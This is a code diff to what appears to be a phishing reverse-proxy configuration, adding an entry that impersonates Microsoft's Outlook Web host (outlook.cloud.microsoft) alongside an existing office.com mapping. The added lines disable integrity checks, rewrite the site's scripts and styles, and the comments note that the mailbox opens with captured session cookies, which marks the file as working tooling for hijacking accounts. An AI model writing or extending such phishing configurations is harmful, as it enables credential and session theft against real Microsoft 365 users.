@@ -152,6 +152,17 @@ proxy_hosts:
       strip_integrity: true
       rewrite_js: true
 
+  # Outlook Web's current home. outlook.office.com 302s here (verified), and the
+  # mailbox renders 200 "Outlook" when approached with captured cookies.
+  - phish_sub: outlook.cloud
+    orig_sub: outlook
+    domain: cloud.microsoft
+    landing: /mail/
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
   # Drift host: www.office.com/ 301s to https://m365.cloud.microsoft/ (200).
   - phish_sub: cloud
     orig_sub: ''
